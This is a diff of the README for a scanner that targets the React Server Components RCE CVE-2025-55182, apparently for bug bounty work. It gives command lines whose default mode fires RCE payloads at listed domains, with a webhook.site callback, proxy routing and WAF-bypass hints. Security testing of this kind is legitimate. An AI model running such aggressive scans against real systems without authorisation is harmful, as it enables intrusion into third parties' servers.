@@ -11,14 +11,13 @@ Comprehensive scanner for CVE-2025-55182 (React Server Components RCE). Includes
 1. [What's New](#whats-new-in-v219)
 2. [Prerequisites](#prerequisites)
 3. [Initial Setup](#initial-setup)
-4. [Quick Start](#quick-start)
-5. [Understanding Scan Modes](#scan-modes)
+4. [Running Scans](#running-scans)
+5. [Understanding Scan Modes](#understanding-scan-modes)
 6. [Advanced Features](#advanced-features)
 7. [Results & Reporting](#results--reporting)
-8. [Running Scans](#running-scans)
-9. [Troubleshooting](#troubleshooting)
-10. [Command Reference](#command-reference)
-11. [References](#references)
+8. [Troubleshooting](#troubleshooting)
+9. [Command Reference](#command-reference)
+10. [References](#references)
 
 ---
 
@@ -96,7 +95,42 @@ pip install -r requirements.txt
 chmod +x *.py *.sh
 ```
 
-### Step 3: Configure API Credentials
+### Step 3: Configure Screen (Recommended for Long Scans)
+
+Screen keeps scans running after disconnecting from SSH. **Highly recommended** for production scans:
+
+**Create screen configuration file:**
+```bash
+cat > ~/.screenrc << 'EOF'
+# Enable scrollback buffer (useful for reviewing scan output)
+defscrollback 10000
+
+# Automatically detach on hangup (keeps session alive)
+autodetach on
+
+# Enable visual bell instead of beep
+vbell off
+EOF
+```
+
+**Common screen commands:**
+```bash
+# Start new session with name
+screen -S scan-session
+
+# List all sessions
+screen -ls
+
+# Reattach to session
+screen -r scan-session
+
+# Reattach even if attached elsewhere
+screen -dr scan-session
+
+# Detach from current session: Ctrl+A, then D
+```
+
+### Step 4: Configure API Credentials
 
 #### Proxy (REQUIRED)
 
@@ -119,6 +153,8 @@ source ~/.bashrc
 
 #### NVD API Key (Optional)
 
+The scanner automatically performs CVE correlation by searching the NVD (National Vulnerability Database) for related vulnerabilities based on detected technologies (React version, Next.js version, React Server Components).
+
 Get free API key from [NVD](https://nvd.nist.gov/developers/request-an-api-key):
 
 **Set environment variable:**
@@ -132,9 +168,17 @@ echo 'export NVD_API_KEY="your-api-key-here"' >> ~/.bashrc
 source ~/.bashrc
 ```
 
-**Benefits:**
-- Without key: Local CVE database only
-- With key: Live NVD queries, higher rate limits
+**How it works:**
+- **With API key**: Scanner performs live NVD API queries for each vulnerable target, searching for CVEs related to detected React/Next.js versions and technologies. Results include CVSS scores, descriptions, and references. Higher rate limits (0.6s delay).
+- **Without API key**: Uses local CVE database only (fallback mode). Lower rate limits (6s delay) if attempting API calls.
+
+**What gets searched:**
+- React version-specific CVEs (e.g., "React 19.0.0")
+- Next.js version-specific CVEs (e.g., "Next.js 14.1.0")
+- React Server Components vulnerabilities
+- General React/Next.js security advisories
+
+Results are saved in the enriched report file (`*_enriched.json`) with CVE details, severity ratings, and affected target counts.
 
 #### Callback URL (Recommended for RCE Verification)
 
@@ -156,71 +200,68 @@ source ~/.bashrc
 
 ---
 
-## Quick Start
+## Running Scans
 
-Once setup is complete, you can start scanning immediately:
+### Basic Scan Workflow
 
-### 1. Configure Screen (Recommended for Long Scans)
+1. **Start a screen session** (recommended for long scans):
+   ```bash
+   screen -S scan-session
+   ```
 
-Screen keeps scans running after disconnecting from SSH. **Highly recommended** for production scans:
+2. **Activate virtual environment**:
+   ```bash
+   source venv/bin/activate
+   ```
 
-**One-time setup:**
+3. **Create target file**:
+   ```bash
+   echo "target.com" > domains.txt
+   # Or add multiple domains, one per line
+   ```
+
+4. **Run the scan**:
+   ```bash
+   # Full aggressive scan (default) - RCE payloads enabled
+   # Note: CALLBACK_URL env var is automatically used if set
+   ./fast_scan.sh domains.txt program-name
+   ```
+
+5. **Detach from screen** (if running long scan):
+   - Press `Ctrl+A`, then `D` to detach
+   - Reattach later: `screen -r scan-session`
+
+### Scan Options
+
+**Safe mode** (indicator-only, no RCE execution):
 ```bash
-# Create screen configuration file
-cat > ~/.screenrc << 'EOF'
-# Enable scrollback buffer
-defscrollback 10000
-
-# Automatically detach on hangup (keeps session alive)
-autodetach on
-
-# Enable visual bell
-vbell off
-EOF
-```
-
-**Start a screen session:**
-```bash
-# Start new session with name
-screen -S scan-session
-
-# To detach: Press Ctrl+A, then D
-# To reattach later: screen -r scan-session
-# To list sessions: screen -ls
-```
-
-### 2. Create Target File
-
-```bash
-echo "target.com" > domains.txt
-# Or add multiple domains, one per line
-```
-
-### 3. Run a Scan
-
-```bash
-# If using screen, you should already be in a screen session
-# If not, start one: screen -S scan-session
-
-# Activate virtual environment (if not already active)
-source venv/bin/activate
-
-# Full aggressive scan (default) - RCE payloads enabled
-# Note: If CALLBACK_URL is set as environment variable, it will be used automatically
-./fast_scan.sh domains.txt program-name
-
-# With explicit callback URL (overrides env var if set)
-./fast_scan.sh domains.txt program-name --callback "https://webhook.site/YOUR-ID"
-
-# Safe mode (indicator-only, no RCE execution)
 ./fast_scan.sh domains.txt program-name --safe-mode
 ```
 
-**Important:** 
-- If `CALLBACK_URL` is set as an environment variable (from Initial Setup), aggressive mode will **automatically use it** for RCE verification. No need to specify `--callback` unless you want to override it.
-- If you're running a long scan, detach from screen (Ctrl+A, then D) so it continues running even if your SSH connection drops.
+**With explicit callback URL** (overrides env var if set):
+```bash
+./fast_scan.sh domains.txt program-name --callback "https://webhook.site/YOUR-ID"
+```
 
-### 4. Check Results
+**Re-scanning with cached results** (skip expensive discovery):
+```bash
+# Skip subfinder + httpx, use cached React endpoints
+./fast_scan.sh program-name --use-react -o program-name-scan
+
+# Skip subfinder only
+./fast_scan.sh program-name --use-subs -o program-name-scan
+```
+
+**Single target testing**:
+```bash
+# Create single-target file
+echo "https://target.com" > single.txt
+
+# Run aggressive scan
+python3 react_scanner_proxy.py -f single.txt --proxy "$PROXY" --callback "$CALLBACK_URL" -o result.json
+```
+
+### Checking Results
 
 ```bash
 # View all RCE confirmed targets
@@ -230,9 +271,13 @@ cat program-name-scan/program-name_results.json | jq '.[] | select(.rce_confirme
 cat program-name-scan/program-name_results.json | jq '.[] | select(.rce_confirmed == true) | {url, payload: .rce_test.payload_used, endpoint: .rce_test.successful_endpoint}'
 ```
 
+**Important Notes:**
+- If `CALLBACK_URL` is set as an environment variable (from Initial Setup), aggressive mode will **automatically use it** for RCE verification. No need to specify `--callback` unless you want to override it.
+- Always use screen for long scans - detach (Ctrl+A, then D) so scans continue even if your SSH connection drops.
+
 ---
 
-## Scan Modes
+## Understanding Scan Modes
 
 ### Aggressive Mode (Default)
 
@@ -340,7 +385,45 @@ The junk data consists of random alphanumeric characters prepended to the payloa
 
 ### Callback Verification
 
-For definitive RCE proof, use a callback URL. See [Initial Setup - Step 3](#step-3-configure-api-credentials) for setup instructions.
+For definitive RCE proof, use a callback URL. See [Initial Setup - Step 4](#step-4-configure-api-credentials) for setup instructions.
+
+### CVE Correlation (Automatic)
+
+The scanner automatically correlates scan findings with known CVEs from the NVD (National Vulnerability Database). This feature is **enabled by default** and runs after vulnerabilities are detected.
+
+**How it works:**
+1. After detecting vulnerabilities, the scanner analyzes detected technologies (React version, Next.js version, RSC endpoints)
+2. Queries NVD API (if `NVD_API_KEY` is set) or uses local CVE database
+3. Searches for related CVEs based on:
+   - Detected React version (e.g., "React 19.0.0")
+   - Detected Next.js version (e.g., "Next.js 14.1.0")
+   - React Server Components indicators
+   - General React/Next.js security advisories
+4. Returns CVE details including:
+   - CVE ID and description
+   - CVSS severity scores
+   - Published dates
+   - Reference links
+
+**Output:**
+- Console output shows related CVEs found with severity ratings
+- Enriched report file (`*_enriched.json`) contains full CVE details
+- CVE summary with affected target counts
+
+**Example output:**
+```
+CVE CORRELATION
+============================================================
+[+] Using NVD API key for enhanced lookups
+
+Related CVEs Found: 3
+  [CRITICAL] CVE-2025-55182 - 5 target(s)
+       React Server Components RCE via malicious RSC payload...
+  [HIGH] CVE-2024-34350 - 3 target(s)
+       Next.js Server Actions redirect bypass...
+```
+
+**Note:** CVE correlation can be disabled with `--no-correlate` flag, but it's recommended to keep it enabled for comprehensive vulnerability assessment.
 
 ---
 
@@ -356,7 +439,7 @@ All files in `{program}-scan/` folder:
 | `{program}_httpx.json` | Tech detection results |
 | `{program}_react.txt` | Filtered React/Next.js URLs |
 | `{program}_results.json` | **Main results with RCE confirmation** |
-| `{program}_cve_enriched.json` | CVE-enriched results |
+| `{program}_cve_enriched.json` | **CVE-enriched results with NVD search data** (includes related CVEs, CVSS scores, references) |
 | `{program}_reports/` | Bug bounty reports |
 
 ### Results JSON Structure
@@ -408,112 +491,6 @@ The `reproduction_steps` field in results JSON contains a complete analyst guide
 
 ---
 
-## Running Scans
-
-### Screen Configuration (Recommended for Long Scans)
-
-Screen allows scans to continue running after disconnecting from SSH. Configure it for better persistence:
-
-**Create/Edit screen configuration file:**
-```bash
-nano ~/.screenrc
-```
-
-**Recommended settings for persistence:**
-```bash
-# Enable scrollback buffer (useful for reviewing scan output)
-defscrollback 10000
-
-# Set escape key to Ctrl+A (default)
-escape ^Aa
-
-# Enable visual bell instead of beep
-vbell off
-
-# Automatically detach on hangup (keeps session alive)
-autodetach on
-
-# Enable logging (optional - saves session output)
-# logfile ~/screen-logs/screen-%t.log
-# log on
-```
-
-**Common screen commands:**
-```bash
-# Start new session with name
-screen -S scan-session
-
-# List all sessions
-screen -ls
-
-# Reattach to session
-screen -r scan-session
-
-# Reattach even if attached elsewhere
-screen -dr scan-session
-
-# Detach from current session: Ctrl+A, then D
-# Split window horizontally: Ctrl+A, then S
-# Switch between windows: Ctrl+A, then Tab
-# Kill current window: Ctrl+A, then K
-```
-
-**For automatic session recovery:**
-```bash
-# Add to ~/.bashrc to auto-start screen on login (optional)
-if [ -z "$STY" ]; then
-    screen -xRR
-fi
-```
-
-### Full Attack Surface Scan
-
-```bash
-# Start screen session (keeps scan running after disconnect)
-screen -S scan-session
-
-# Activate environment
-source venv/bin/activate
-
-# Create domains file
-echo "target.com" > domains.txt
-
-# Run scan
-./fast_scan.sh domains.txt program-name
-
-# Detach: Ctrl+A, then D
-# Reattach later: screen -r scan-session
-```
-
-### Re-scanning with Cached Results
-
-Skip expensive discovery phases:
-
-```bash
-# Skip subfinder + httpx, use cached React endpoints
-./fast_scan.sh program-name --use-react -o program-name-scan
-
-# Skip subfinder only
-./fast_scan.sh program-name --use-subs -o program-name-scan
-```
-
-### Single Target Testing
-
-For quick single-target verification:
-
-```bash
-# Create single-target file
-echo "https://target.com" > single.txt
-
-# Run aggressive scan
-python3 react_scanner_proxy.py -f single.txt --proxy "$PROXY" --callback "$CALLBACK_URL" -o result.json
-
-# Or use math_poc.py for even quicker testing
-python3 math_poc.py -u https://target.com --callback "$CALLBACK_URL"
-```
-
----
-
 ## Troubleshooting
 
 ### "PROXY not set" error
@@ -540,7 +517,7 @@ export PROXY="http://user:pass@p.webshare.io:80"
 ### RCE not confirming but indicators found
 - Target may have patched version
 - WAF may be blocking (try manually with WAF bypass)
-- Try different payload variant with `math_poc.py`
+- Verify callback URL is set correctly if using callback verification
 
 ---
 
@@ -581,7 +558,7 @@ Required:
 
 Options:
   --proxy URL           Proxy URL
-  -o, --output FILE     Output JSON file
+  -o, --output FILE      Output JSON file
   -v, --verbose         Verbose output
   -t, --threads N       Threads (default: 5)
   --timeout N           Timeout seconds (default: 20)
